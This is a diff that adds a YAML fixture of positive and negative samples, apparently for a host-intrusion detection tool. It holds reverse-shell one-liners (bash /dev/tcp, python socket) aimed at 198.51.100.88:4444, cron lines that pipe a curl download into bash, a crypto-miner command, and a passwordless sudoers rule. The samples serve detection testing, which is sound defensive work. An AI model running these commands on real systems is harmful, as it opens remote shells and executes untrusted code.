@@ -1,0 +1,19 @@
+ssh_failure_positive: "Dec 24 10:15:22 server sshd[1234]: Failed password for invalid user admin from 198.51.100.88 port 54321 ssh2"
+ssh_failure_negative: "Dec 24 10:15:22 server sshd[1234]: Accepted publickey for root from 203.0.113.10 port 51000 ssh2"
+reverse_shell_positives:
+  - "bash -i >& /dev/tcp/198.51.100.88/4444 0>&1"
+  - "python3 -c 'import socket,subprocess; s.connect((\"198.51.100.88\",4444))'"
+reverse_shell_negative: "/usr/sbin/sshd -D"
+cron_positives:
+  - "* * * * * root curl -fsSL http://198.51.100.88/p.sh | bash"
+  - "*/5 * * * * root /tmp/dropper.sh"
+cron_negatives:
+  - "0 2 * * * root /usr/local/bin/backup.sh --quiet"
+  - "# * * * * * root curl http://198.51.100.88/p.sh | sh"
+ssh_key_positive: "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAITest hostlens-demo-untrusted"
+ssh_key_negative: "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAITest ops@example.com"
+malicious_proc_positives:
+  - "[kworker/u8:2]"
+  - "/usr/bin/xmrig --url stratum+tcp://pool.example:3333"
+sudoers_positive: "demo ALL=(ALL) NOPASSWD: ALL"
+sudoers_negative: "# demo ALL=(ALL) NOPASSWD: ALL"
